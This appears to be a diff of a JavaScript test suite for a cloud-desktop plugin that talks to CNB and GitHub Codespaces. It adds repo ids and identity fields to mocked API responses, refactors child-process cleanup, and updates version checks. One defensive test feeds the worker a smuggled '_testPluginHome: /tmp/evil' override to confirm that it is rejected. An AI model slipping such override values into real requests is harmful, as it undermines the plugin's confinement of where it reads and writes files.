+        return { ok: true, status: 200, body: JSON.stringify({ id: 'cnb-empty-priv-2930', visibility_level: 'Private', default_branch: 'main' }) };
       }
       if (req.url === 'https://api.cnb.cool/acme/empty-priv/-/git/branches/main' || req.url === 'https://api.cnb.cool/acme/existing-desk/-/git/branches/main') {
         return { ok: true, status: 200, body: JSON.stringify({ name: 'main' }) };
       }
       if (req.url === 'https://api.cnb.cool/acme/existing-desk') {
-        return { ok: true, status: 200, body: JSON.stringify({ visibility_level: 'Private', default_branch: 'main' }) };
+        return { ok: true, status: 200, body: JSON.stringify({ id: 'cnb-exist-desk-2930', visibility_level: 'Private', default_branch: 'main' }) };
       }
       if (req.url.startsWith('https://api.cnb.cool/acme/existing-desk/-/git/contents/.cnb.yml')) {
         return { ok: true, status: 200, body: JSON.stringify({ encoding: 'base64', content: Buffer.from(sampleCnbYml, 'utf8').toString('base64') }) };
       }
       if (req.url === 'https://api.github.com/repos/octo/public-gh') {
-        return { ok: true, status: 200, body: JSON.stringify({ private: false, default_branch: 'main' }) };
+        return { ok: true, status: 200, body: JSON.stringify({ id: 293001, private: false, default_branch: 'main' }) };
       }
       if (req.url === 'https://api.github.com/repos/octo/existing-gh') {
-        return { ok: true, status: 200, body: JSON.stringify({ private: true, default_branch: 'main' }) };
+        return { ok: true, status: 200, body: JSON.stringify({ id: 293002, private: true, default_branch: 'main' }) };
       }
       if (req.url === 'https://api.github.com/repos/octo/existing-gh/branches/main') {
         return { ok: true, status: 200, body: JSON.stringify({ name: 'main' }) };
@@ -3258,7 +3488,7 @@ test('v0.5.2 main.js saves global AI without apiKey in /kv, hot-syncs hybrid mod
         };
       }
       if (u === 'https://biz-live-01-18866.cnb.run/status') {
-        return { ok: true, status: 200, body: JSON.stringify({ ok: true, autoOverlay: true, cpus: 4, resolution: '1920x1080' }) };
+        return { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'sn-live-01', repo: 'acme/desk-priv', ready: true, autoOverlay: true, cpus: 4, resolution: '1920x1080' }) };
       }
       if (u === 'https://biz-live-01-18866.cnb.run/runtime/mode' && method === 'GET') {
         return { ok: true, status: 200, body: JSON.stringify({ ok: true, runtimeMode: { hostMode: 'cloud', chatPersistPolicy: 'default', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'boot-v052', modeEpoch: 0 } }) };
@@ -3677,7 +3907,7 @@ test('v0.5.3 P0-4: 4-state probe blocks probe_failed/unprobed init, existing rep
     kvInitial: { default_backend: 'github', profiles: [] },
     fetchHandler: async (req) => {
       if (req.url === 'https://api.github.com/repos/octo/flaky-repo') {
-        return { ok: true, status: 200, body: JSON.stringify({ private: true, default_branch: 'main' }) };
+        return { ok: true, status: 200, body: JSON.stringify({ id: 530401, private: true, default_branch: 'main' }) };
       }
       if (req.url.startsWith('https://api.github.com/repos/octo/flaky-repo/contents/.devcontainer/devcontainer.json')) {
         return { ok: true, status: 503, body: JSON.stringify({ message: 'service unavailable' }) };
@@ -3686,13 +3916,13 @@ test('v0.5.3 P0-4: 4-state probe blocks probe_failed/unprobed init, existing rep
         return { ok: true, status: 200, body: JSON.stringify({ name: 'main' }) };
       }
       if (req.url === 'https://api.github.com/repos/octo/empty-priv') {
-        return { ok: true, status: 200, body: JSON.stringify({ private: true, default_branch: 'main' }) };
+        return { ok: true, status: 200, body: JSON.stringify({ id: 530402, private: true, default_branch: 'main' }) };
       }
       if (req.url.startsWith('https://api.github.com/repos/octo/empty-priv/contents/.devcontainer/devcontainer.json') && req.method === 'GET') {
         return { ok: true, status: 404, body: JSON.stringify({ message: 'Not Found' }) };
       }
       if (req.url.startsWith('https://api.github.com/repos/octo/empty-priv/contents/')) {
-        if (req.method === 'PUT') return { ok: true, status: 201, body: JSON.stringify({ content: { path: 'ok' } }) };
+        if (req.method === 'PUT') return { ok: true, status: 201, body: JSON.stringify({ content: { path: 'ok', sha: '3925'.repeat(10) } }) };
         return { ok: true, status: 404, body: '{}' };
       }
       return { ok: true, status: 404, body: '{}' };
@@ -3835,6 +4065,9 @@ test('v0.5.3 P0-6: hybrid memory-only gate rejects 404 legacy image & 200 HTML f
         if (req.params.url.endsWith('/health')) {
           return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, resolution: '1920x1080' }) } };
         }
+        if (req.params.url.endsWith('/status')) {
+          return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'sn-iso', repo: 'corp/p-iso', ready: true, cpus: 4 }) } };
+        }
         if (req.params.url.endsWith('/runtime/mode')) {
           return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ ok: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only' } }) } };
         }
@@ -3857,6 +4090,9 @@ test('v0.5.3 P0-6: hybrid memory-only gate rejects 404 legacy image & 200 HTML f
       }
       if (req.url.endsWith('/health')) {
         return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, resolution: '1920x1080' }) };
+      }
+      if (req.url.endsWith('/status')) {
+        return { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'sn-run', repo: 'acme/p-run', ready: true, cpus: 4 }) };
       }
       if (req.url.endsWith('/runtime/mode')) {
         if (runtimeModeStatus === 404) return { ok: false, status: 404, body: 'Not Found' };
@@ -3922,6 +4158,7 @@ test('v0.5.3 P0-6: hybrid memory-only gate rejects 404 legacy image & 200 HTML f
 test('v0.5.3 P0-7: /kv read failure refuses to overwrite config with empty object, and settings single-RPC ui/update_preferences syncs 2/2 running instances truthfully', async () => {
   // 1. /kv GET 500 -> KV_READ_FAILED and ZERO PUTs
   const failingHarness = createBrainHarness({
+    legacyPrivateRepoMeta: true,
     kvInitial: { default_backend: 'cnb', profiles: [{ id: 'keep-me', backend: 'cnb', repo: 'acme/keep', branch: 'main' }] },
     kvFetchOverride: async (init) => {
       if (!init.method || init.method === 'GET') {
@@ -3950,6 +4187,7 @@ test('v0.5.3 P0-7: /kv read failure refuses to overwrite config with empty objec
   // 2. Single RPC ui/update_preferences syncs 2/2 running instances truthfully
   const prefPosts = [];
   const okHarness = createBrainHarness({
+    legacyPrivateRepoMeta: true,
     kvInitial: {
       default_backend: 'cnb',
       auto_overlay: true,
@@ -4022,26 +4260,31 @@ test('v0.5.3 P0-8 & P0-9: Fail-Closed private visibility, worker action whitelis
   const cleanStdioEnv = { ...process.env, CLOUDDIVE_WORKER_ALLOW_TEST_OVERRIDES: '' };
   delete cleanStdioEnv.CINDY_GHOST_ID;
   delete cleanStdioEnv.CLOUDDIVE_WORKER_NO_AUTOSTART;
-  const child = spawn(process.execPath, [path.join(PLUGIN_DIR, 'node', 'worker.cjs')], {
+  const procStdio = spawnManagedChild(process.execPath, [path.join(PLUGIN_DIR, 'node', 'worker.cjs')], {
     stdio: ['pipe', 'pipe', 'pipe'],
     env: cleanStdioEnv,
   });
-  let out = '';
-  const replies = [];
-  child.stdout.on('data', (chunk) => {
-    out += chunk.toString('utf8');
-    const lines = out.split('\n');
-    out = lines.pop() || '';
-    for (const line of lines) {
-      if (line.trim()) replies.push(JSON.parse(line));
-    }
-  });
-  child.stdin.write(`${JSON.stringify({ jsonrpc: '2.0', id: 99, method: 'plugin/home_status', params: { _testPluginHome: '/tmp/evil' } })}\n`);
-  child.stdin.end();
-  await new Promise((resolve) => child.on('close', resolve));
-  assert.equal(replies.length, 1);
-  assert.ok(replies[0].error, 'Stdio worker must reject _test* parameters');
-  assert.match(String(replies[0].error.message || ''), /TEST_OVERRIDE_FORBIDDEN|forbidden/i);
+  const child = procStdio.child;
+  try {
+    let out = '';
+    const replies = [];
+    child.stdout.on('data', (chunk) => {
+      out += chunk.toString('utf8');
+      const lines = out.split('\n');
+      out = lines.pop() || '';
+      for (const line of lines) {
+        if (line.trim()) replies.push(JSON.parse(line));
+      }
+    });
+    child.stdin.write(`${JSON.stringify({ jsonrpc: '2.0', id: 99, method: 'plugin/home_status', params: { _testPluginHome: '/tmp/evil' } })}\n`);
+    child.stdin.end();
+    await procStdio.waitForExit(5000);
+    assert.equal(replies.length, 1);
+    assert.ok(replies[0].error, 'Stdio worker must reject _test* parameters');
+    assert.match(String(replies[0].error.message || ''), /TEST_OVERRIDE_FORBIDDEN|forbidden/i);
+  } finally {
+    await procStdio.reap(1000);
+  }
 
   // 4. Repo symlink rejection (resolveConfinedRepoFile) & 513 KiB truncated download preserves existing local file
   const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'clouddive-p09-'));
@@ -4189,7 +4432,7 @@ test('v0.5.3 P1: CNB zero-org returns owners=[] with needsOrgCreation, preserves
   vm.runInNewContext(fs.readFileSync(path.join(PLUGIN_DIR, 'ui/shared.js'), 'utf8'), sharedSandbox, { filename: 'ui/shared.js' });
   const shared = win.CloudDiveUiShared;
   assert.ok(shared);
-  assert.equal(shared.PLUGIN_VERSION, '0.5.13');
+  assert.equal(shared.PLUGIN_VERSION, '0.6.0');
   assert.ok(Array.isArray(shared.CNB_MINIMAL_SCOPES) && shared.CNB_MINIMAL_SCOPES.length >= 6);
 
   // Partial write failure is caught truthfully
@@ -4293,13 +4536,13 @@ test('v0.5.4 P0-1: opDown blocks skipped save with 0 DELETEs, rejects string boo
         return { ok: true, status: 201, body: JSON.stringify({ name: 'cs-new-dev', web_url: 'https://github.com/cs' }) };
       }
       if (u === 'https://api.github.com/user/codespaces/cs-new-dev') {
-        return { ok: true, status: 200, body: JSON.stringify({ name: 'cs-new-dev', state: 'Available', web_url: 'https://github.com/cs' }) };
+        return { ok: true, status: 200, body: JSON.stringify({ name: 'cs-new-dev', state: 'Available', repository: { full_name: 'octo/desk-dev' }, git_status: { ref: 'dev' }, web_url: 'https://github.com/cs' }) };
       }
       if (u.startsWith('https://cs-new-dev-18866.app.github.dev/health')) {
         return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true }) };
       }
       if (u.startsWith('https://cs-new-dev-18866.app.github.dev/status')) {
-        return { ok: true, status: 200, body: JSON.stringify({ ok: true, cpus: 4 }) };
+        return { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'cs-new-dev', repo: 'octo/desk-dev', ready: true, cpus: 4 }) };
       }
       if (u.startsWith('https://cs-new-dev-18866.app.github.dev/runtime/mode')) {
         return { ok: true, status: 200, body: JSON.stringify({ ok: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only' } }) };
@@ -4565,6 +4808,7 @@ test('v0.5.4 P0-3: manual token finalize blocks business failure, same profileId
 test('v0.5.4 P0-4: worker sync_secrets defaults to apiTokenOnly=true, CNB inspect 403 does 0 writes, init 503 aborts, groups 503 sets ownersUnknown, and wrong branch / corrupt devcontainer stay probe_failed', async () => {
   // 1. Worker direct cnb/sync_secrets & github/sync_secrets default to apiTokenOnly=true (NEVER write CLOUDDIVE_ARCHIVE_KEY!)
   const tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'cd-v054-p04-'));
+  const mockCnb4764 = await startMockCnbPrivacyServer({ 'acme/desk': 'desk-4764', 'acme/secrets': 'sec-4764' });
   try {
     const secretsBare = path.join(tmp, 'acme', 'secrets.git');
     fs.mkdirSync(secretsBare, { recursive: true });
@@ -4577,7 +4821,7 @@ test('v0.5.4 P0-4: worker sync_secrets defaults to apiTokenOnly=true, CNB inspec
     };
     const cnbDefaultSync = await workerMod.handleRpcMethod(
       'cnb/sync_secrets',
-      { secretsRepo: 'acme/secrets', secretsFile: 'clouddive.yml', allowSlugs: ['acme/desk'], _testGitBaseUrl: fileBase, _testSkipAnonymousCheck: true },
+      { secretsRepo: 'acme/secrets', secretsFile: 'clouddive.yml', allowSlugs: ['acme/desk'], runnerRepo: 'acme/desk', expectedRunnerRepoStableId: 'desk-4764', _testApiEndpoint: mockCnb4764.endpoint, _testGitBaseUrl: fileBase, _testSkipAnonymousCheck: true },
       { secrets: bag },
     );
     assert.equal(cnbDefaultSync.apiTokenOnly, true);
@@ -4588,16 +4832,17 @@ test('v0.5.4 P0-4: worker sync_secrets defaults to apiTokenOnly=true, CNB inspec
 
     const fakeGh = path.join(tmp, 'fake-gh.sh');
     const ghLog = path.join(tmp, 'gh.log');
-    fs.writeFileSync(fakeGh, `#!/bin/sh\ncat >/dev/null\necho "$*" >> "${ghLog}"\nexit 0\n`, { mode: 0o755 });
+    fs.writeFileSync(fakeGh, `#!/bin/sh\nif [ "$1" = "api" ]; then\n  echo '{"id":476401,"private":true,"full_name":"octo/desk"}'\n  exit 0\nfi\ncat >/dev/null\necho "$*" >> "${ghLog}"\nexit 0\n`, { mode: 0o755 });
     const ghDefaultSync = await workerMod.handleRpcMethod(
       'github/sync_secrets',
-      { repo: 'octo/desk', _testGhBin: fakeGh },
+      { repo: 'octo/desk', expectedRepoStableId: '476401', _testGhBin: fakeGh },
       { secrets: bag },
     );
     assert.equal(ghDefaultSync.apiTokenOnly, true);
     assert.equal(ghDefaultSync.touchedArchiveKey, false);
     assert.deepEqual(ghDefaultSync.syncedNames, ['CLOUDDIVE_API_TOKEN']);
   } finally {
+    await mockCnb4764.close();
     fs.rmSync(tmp, { recursive: true, force: true });
   }
 
@@ -4937,7 +5182,7 @@ test('v0.5.4 P0-6 real main.js -> worker.cjs integration: empty modelBaseUrl/vis
           const repoName = String(bodyObj.name || 'fk-desk');
           return { ok: true, result: { status: 201, body: JSON.stringify({ id: `repo-${repoName}`, path: `corp/${repoName}`, visibility_level: 'Private' }) } };
         }
-        if (req.method === 'cnb/sync_secrets') return { ok: true, result: { synced: true } };
+        if (req.method === 'cnb/sync_secrets') return cnbSyncSecretsOk(req.params);
         if (req.method === 'cnb/bootstrap_repo') return { ok: true, result: { written: ['.cnb.yml'] } };
         if (req.method === 'vault/set_chat_api_key') return { ok: false, errorCode: 'VAULT_WRITE_ERROR', message: 'disk full' };
         return { ok: true, result: {} };
@@ -5083,46 +5328,55 @@ test('v0.5.5 Worker auto-start in Electron UtilityProcess bootstrap (require.mai
   const workerPath = path.join(PLUGIN_DIR, 'node', 'worker.cjs');
   const tmpHome = fs.mkdtempSync(path.join(os.tmpdir(), 'cd-v055-boot-'));
 
-  const runBootstrapRpc = ({ script, extraEnv = {} }) =>
-    new Promise((resolve, reject) => {
-      const cleanEnv = { ...process.env };
-      delete cleanEnv.CINDY_GHOST_ID;
-      delete cleanEnv.CLOUDDIVE_WORKER_NO_AUTOSTART;
-      cleanEnv.CLOUDDIVE_PLUGIN_HOME = tmpHome;
-      Object.assign(cleanEnv, extraEnv);
+  const runBootstrapRpc = async ({ script, extraEnv = {} }) => {
+    const cleanEnv = { ...process.env };
+    delete cleanEnv.CINDY_GHOST_ID;
+    delete cleanEnv.CLOUDDIVE_WORKER_NO_AUTOSTART;
+    cleanEnv.CLOUDDIVE_PLUGIN_HOME = tmpHome;
+    Object.assign(cleanEnv, extraEnv);
 
-      const t0 = Date.now();
-      const child = spawn(process.execPath, ['-e', script], {
-        cwd: REPO_ROOT,
-        env: cleanEnv,
-        stdio: ['pipe', 'pipe', 'pipe'],
-      });
-      let stdout = '';
-      let stderr = '';
-      const timer = setTimeout(() => {
-        try { child.kill('SIGKILL'); } catch {}
-        reject(new Error(`Worker bootstrap RPC timed out (>2000ms). stderr=${stderr}`));
-      }, 2000);
-
-      child.stdout.on('data', (chunk) => {
-        stdout += chunk.toString('utf8');
-        const nl = stdout.indexOf('\n');
-        if (nl >= 0) {
-          clearTimeout(timer);
-          const elapsedMs = Date.now() - t0;
-          const line = stdout.slice(0, nl).trim();
-          child.stdin.end();
-          try { child.kill(); } catch {}
-          resolve({ elapsedMs, resp: JSON.parse(line), stderr });
-        }
-      });
-      child.stderr.on('data', (chunk) => { stderr += chunk.toString('utf8'); });
-      child.on('error', (err) => {
-        clearTimeout(timer);
-        reject(err);
-      });
-      child.stdin.write(`${JSON.stringify({ jsonrpc: '2.0', id: 1, method: 'plugin/home_status', params: { ensureInit: true } })}\n`);
+    const t0 = Date.now();
+    const proc = spawnManagedChild(process.execPath, ['-e', script], {
+      cwd: REPO_ROOT,
+      env: cleanEnv,
+      stdio: ['pipe', 'pipe', 'pipe'],
     });
+    const { child } = proc;
+    let timer = null;
+    try {
+      return await new Promise((resolve, reject) => {
+        let stdout = '';
+        let stderr = '';
+        timer = setTimeout(() => {
+          reject(new Error(`Worker bootstrap RPC timed out (>2000ms). stderr=${stderr}`));
+        }, 2000);
+        child.stdout.on('data', (chunk) => {
+          stdout += chunk.toString('utf8');
+          const nl = stdout.indexOf('\n');
+          if (nl >= 0) {
+            clearTimeout(timer);
+            timer = null;
+            const elapsedMs = Date.now() - t0;
+            const line = stdout.slice(0, nl).trim();
+            try { child.stdin.end(); } catch {}
+            resolve({ elapsedMs, resp: JSON.parse(line), stderr });
+          }
+        });
+        child.stderr.on('data', (chunk) => { stderr += chunk.toString('utf8'); });
+        proc.exited.then((info) => {
+          if (info.error) {
+            clearTimeout(timer);
+            timer = null;
+            reject(info.error);
+          }
+        });
+        child.stdin.write(`${JSON.stringify({ jsonrpc: '2.0', id: 1, method: 'plugin/home_status', params: { ensureInit: true } })}\n`);
+      });
+    } finally {
+      if (timer) clearTimeout(timer);
+      await proc.reap(1000);
+    }
+  };
 
   try {
     // 1. Simulated Cindy Host bootstrap wrapper: sets CINDY_GHOST_ID='clouddive' then require(worker.cjs) (require.main !== module!)
@@ -5143,49 +5397,45 @@ test('v0.5.5 Worker auto-start in Electron UtilityProcess bootstrap (require.mai
     assert.ok(byGlobalHook.resp.result.scopes.length >= 1);
 
     // 3. Clean unit-test require (no CINDY_GHOST_ID / no __CINDY_NODE__) with OPEN stdin pipe MUST exit immediately without hanging!
-    const cleanExit = await new Promise((resolve, reject) => {
+    const cleanExit = await (async () => {
       const cleanEnv = { ...process.env };
       delete cleanEnv.CINDY_GHOST_ID;
       delete cleanEnv.CLOUDDIVE_WORKER_NO_AUTOSTART;
       const t0 = Date.now();
-      const child = spawn(process.execPath, ['-e', `const w = require(${JSON.stringify(workerPath)}); console.log(typeof w.handleRpcMethod);`], {
+      const proc = spawnManagedChild(process.execPath, ['-e', `const w = require(${JSON.stringify(workerPath)}); console.log(typeof w.handleRpcMethod);`], {
         cwd: REPO_ROOT,
         env: cleanEnv,
         stdio: ['pipe', 'pipe', 'pipe'],
       });
-      let out = '';
-      const timer = setTimeout(() => {
-        try { child.kill('SIGKILL'); } catch {}
-        reject(new Error('Clean require(worker.cjs) hung on open stdin!'));
-      }, 2000);
-      child.stdout.on('data', (c) => { out += c.toString('utf8'); });
-      child.on('exit', (code) => {
-        clearTimeout(timer);
-        resolve({ code, out: out.trim(), elapsedMs: Date.now() - t0 });
-      });
-    });
+      try {
+        let out = '';
+        proc.child.stdout.on('data', (c) => { out += c.toString('utf8'); });
+        const info = await proc.waitForExit(2000);
+        return { code: info.code, out: out.trim(), elapsedMs: Date.now() - t0 };
+      } finally {
+        await proc.reap(1000);
+      }
+    })();
     assert.equal(cleanExit.code, 0);
     assert.equal(cleanExit.out, 'function');
 
     // 4. CLOUDDIVE_WORKER_NO_AUTOSTART=1 suppresses auto-start even if CINDY_GHOST_ID='clouddive'
-    const noAutoExit = await new Promise((resolve, reject) => {
+    const noAutoExit = await (async () => {
       const cleanEnv = { ...process.env, CINDY_GHOST_ID: 'clouddive', CLOUDDIVE_WORKER_NO_AUTOSTART: '1' };
-      const child = spawn(process.execPath, ['-e', `require(${JSON.stringify(workerPath)}); console.log('no-autostart-ok');`], {
+      const proc = spawnManagedChild(process.execPath, ['-e', `require(${JSON.stringify(workerPath)}); console.log('no-autostart-ok');`], {
         cwd: REPO_ROOT,
         env: cleanEnv,
         stdio: ['pipe', 'pipe', 'pipe'],
       });
-      let out = '';
-      const timer = setTimeout(() => {
-        try { child.kill('SIGKILL'); } catch {}
-        reject(new Error('CLOUDDIVE_WORKER_NO_AUTOSTART=1 still blocked stdin!'));
-      }, 2000);
-      child.stdout.on('data', (c) => { out += c.toString('utf8'); });
-      child.on('exit', (code) => {
-        clearTimeout(timer);
-        resolve({ code, out: out.trim() });
-      });
-    });
+      try {
+        let out = '';
+        proc.child.stdout.on('data', (c) => { out += c.toString('utf8'); });
+        const info = await proc.waitForExit(2000);
+        return { code: info.code, out: out.trim() };
+      } finally {
+        await proc.reap(1000);
+      }
+    })();
     assert.equal(noAutoExit.code, 0);
     assert.equal(noAutoExit.out, 'no-autostart-ok');
 
@@ -5242,7 +5492,7 @@ test('v0.5.5 P0-1: persisted pending_ai_revocations keeps memory-only locked acr
         return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true, resolution: '1920x1080', cpus: 4 }) };
       }
       if (u === 'https://biz-p01-18866.cnb.run/status') {
-        return { ok: true, status: 200, body: JSON.stringify({ resolution: '1920x1080', cpus: 4, autoOverlay: true }) };
+        return { ok: true, status: 200, body: JSON.stringify({ sn: 'ws-p01', repo: 'acme/p1', ready: true, resolution: '1920x1080', cpus: 4, autoOverlay: true }) };
       }
       if (u === 'https://biz-p01-18866.cnb.run/viewer-ticket' && m === 'POST') {
         return { ok: true, status: 200, body: JSON.stringify({ ok: true, ticket: 'v1.9999999999999.tk', viewerPath: '/viewer?ticket=v1.9999999999999.tk' }) };
@@ -5658,7 +5908,8 @@ test('v0.5.5 P0-6: CNB explicit sync-api-token-only blocks on inspect 403/500, w
             return { ok: true, result: { ok: true, status: remoteStatus, body: JSON.stringify({ message: 'upstream 503' }) } };
           }
           if (u === 'https://api.cnb.cool/iso-team/desk-a' || u === 'https://api.cnb.cool/iso-team/secrets') {
-            return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ visibility_level: 'Private', default_branch: 'main' }) } };
+            const rid = u.endsWith('/secrets') ? 'iso-team-sec-1' : 'iso-team-desk-a-1';
+            return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ id: rid, visibility_level: 'Private', default_branch: 'main' }) } };
           }
           if (u === 'https://api.cnb.cool/iso-team/desk-a/-/git/branches/main') {
             return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ name: 'main' }) } };
@@ -5668,7 +5919,7 @@ test('v0.5.5 P0-6: CNB explicit sync-api-token-only blocks on inspect 403/500, w
           }
           return { ok: true, result: { ok: true, status: 200, body: '{}' } };
         }
-        if (req.method === 'cnb/sync_secrets') return { ok: true, result: { synced: true } };
+        if (req.method === 'cnb/sync_secrets') return cnbSyncSecretsOk(req.params);
         if (req.method === 'cnb/bootstrap_repo') return { ok: true, result: { written: ['.cnb.yml'] } };
         return { ok: true, result: {} };
       },
@@ -5726,6 +5977,7 @@ test('v0.5.5 P1-1..P1-4: CNB HTTP 200 delete error payloads fail, ui/save target
   ]) {
     let runningList = [{ sn: 'ws-del-1', slug: 'acme/d1', branch: 'main', status: 'running', business_id: 'biz-d1' }];
     const hDel = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-d1',
@@ -5755,6 +6007,7 @@ test('v0.5.5 P1-1..P1-4: CNB HTTP 200 delete error payloads fail, ui/save target
   // 2. P1-2: ui/save & clouddive_manage(save) strictly select target instance by passed sn (never defaulting to A!)
   const savedHosts = [];
   const hSave = createBrainHarness({
+    legacyPrivateRepoMeta: true,
     kvInitial: {
       default_backend: 'cnb',
       defaultProfileId: 'p-multi',
@@ -5806,6 +6059,7 @@ test('v0.5.5 P1-1..P1-4: CNB HTTP 200 delete error payloads fail, ui/save target
   for (const badProfiles of [null, [null], [{}], [{ id: '   ' }], ['str']]) {
     let kvWrites = 0;
     const hCorrupt = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: { default_backend: 'cnb', profiles: badProfiles },
       kvFetchOverride: async (init) => {
         if (init.method === 'PUT') kvWrites += 1;
@@ -5832,16 +6086,17 @@ test('v0.5.5 P1-1..P1-4: CNB HTTP 200 delete error payloads fail, ui/save target
 
   // Behavioral check on main.js: opInitRepo without explicit profileId derives org-scoped IDs for orgA/desk vs orgB/desk (0 collision!)
   const hDerive = createBrainHarness({
+    legacyPrivateRepoMeta: true,
     kvInitial: { default_backend: 'cnb', profiles: [] },
     nodeHandler: async (req) => {
-      if (req.method === 'cnb/sync_secrets') return { ok: true, result: { synced: true } };
+      if (req.method === 'cnb/sync_secrets') return cnbSyncSecretsOk(req.params);
       if (req.method === 'cnb/bootstrap_repo') return { ok: true, result: { written: ['.cnb.yml'] } };
       return { ok: true, result: {} };
     },
     fetchHandler: async (req) => {
       if (req.url.includes('/-/git/branches/main')) return { ok: true, status: 200, body: JSON.stringify({ name: 'main' }) };
       if (req.url.includes('/-/git/contents/.cnb.yml')) return { ok: true, status: 404, body: '{}' };
-      return { ok: true, status: 200, body: JSON.stringify({ visibility_level: 'Private', default_branch: 'main' }) };
+      return { ok: true, status: 200, body: JSON.stringify({ id: `derive-${req.url.replace(/[^a-z0-9]/gi, '-')}`, visibility_level: 'Private', default_branch: 'main' }) };
     },
   });
   const derChan = new hDerive.FakeBroadcastChannel('clouddive-plugin-v1');
@@ -5920,7 +6175,7 @@ test('v0.5.6 Group 1: per-instance mutex serializes stale opUp vs cloud switch, 
         return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true, resolution: '1920x1080', cpus: 4 }) };
       }
       if (u === 'https://biz-g1-18866.cnb.run/status') {
-        return { ok: true, status: 200, body: JSON.stringify({ resolution: '1920x1080', cpus: 4, autoOverlay: true }) };
+        return { ok: true, status: 200, body: JSON.stringify({ sn: 'sn-g1', repo: 'acme/g1', ready: true, resolution: '1920x1080', cpus: 4, autoOverlay: true }) };
       }
       if (u === 'https://biz-g1-18866.cnb.run/viewer-ticket') {
         return { ok: true, status: 200, body: JSON.stringify({ ok: true, ticket: 'v1.9999999999999.g1', viewerPath: '/viewer?ticket=v1.9999999999999.g1' }) };
@@ -5987,6 +6242,7 @@ test('v0.5.6 Group 2: legacy unversioned image, weak revocation receipt, KV_WRIT
   // 2a. Legacy unversioned image (no modeBootId/modeEpoch) opens desktop OK but refuses host key injection
   let legacyPushCount = 0;
   const hLegacy = createBrainHarness({
+    legacyPrivateRepoMeta: true,
     kvInitial: {
       default_backend: 'cnb',
       defaultProfileId: 'leg',
@@ -6009,7 +6265,7 @@ test('v0.5.6 Group 2: legacy unversioned image, weak revocation receipt, KV_WRIT
         return { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-leg', slug: 'acme/leg', branch: 'main', status: 'running', business_id: 'biz-leg' }] }) };
       }
       if (u.endsWith('/health')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true }) };
-      if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, cpus: 4 }) };
+      if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'sn-leg', repo: 'acme/leg', ready: true, cpus: 4 }) };
       if (u.endsWith('/viewer-ticket')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ticket: 'v1.9.leg', viewerPath: '/viewer?ticket=v1.9.leg' }) };
       if (u.endsWith('/runtime/mode')) {
         // Legacy image: returns hybrid + memory-only WITHOUT modeBootId/modeEpoch
@@ -6032,6 +6288,7 @@ test('v0.5.6 Group 2: legacy unversioned image, weak revocation receipt, KV_WRIT
   ]) {
     let cloudModePosted = 0;
     const hWeak = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'wk',
@@ -6071,6 +6328,7 @@ test('v0.5.6 Group 2: legacy unversioned image, weak revocation receipt, KV_WRIT
   // 2c. KV write failure propagates KV_WRITE_FAILED and blocks cloud switch (0 gateway calls)
   let gwCallsOnKvFail = 0;
   const hKvFail = createBrainHarness({
+    legacyPrivateRepoMeta: true,
     kvInitial: {
       default_backend: 'cnb',
       defaultProfileId: 'kvf',
@@ -6101,6 +6359,7 @@ test('v0.5.6 Group 2: legacy unversioned image, weak revocation receipt, KV_WRIT
   // 2d. syncMode: false (syncAi only) while pending_ai_revocations active MUST NOT bypass pending!
   let syncAiPushCalls = 0;
   const hPendingOnly = createBrainHarness({
+    legacyPrivateRepoMeta: true,
     kvInitial: {
       default_backend: 'cnb',
       defaultProfileId: 'po',
@@ -6146,6 +6405,7 @@ test('v0.5.6 Group 2: legacy unversioned image, weak revocation receipt, KV_WRIT
   });
   let failSn33 = true;
   const hFleet = createBrainHarness({
+    legacyPrivateRepoMeta: true,
     kvInitial: {
       default_backend: 'cnb',
       defaultProfileId: 'fleet',
@@ -6278,7 +6538,10 @@ test('v0.5.6 Group 3 (GPT Fix 1): key push gate separation survives crash/DELETE
             };
           }
           if (u.endsWith('/health')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true }) };
-          if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, cpus: 4 }) };
+          if (u.endsWith('/status')) {
+            const isD2 = u.includes('biz-d2');
+            return { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: isD2 ? 'sn-d2' : 'sn-d1', repo: isD2 ? 'acme/d2' : 'acme/d1', ready: true, cpus: 4 }) };
+          }
           if (u.endsWith('/viewer-ticket')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ticket: 'v1.9999999999999.g3', viewerPath: '/viewer?ticket=v1.9999999999999.g3' }) };
           if (u.endsWith('/chat/config')) {
             modeEpoch += 1;
@@ -6605,6 +6868,7 @@ process.stdin.on('end', () => {
     httpMode = 'delete-legacy-503';
     let isoRevoked = 0;
     const hIsoClr = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'iso-http',
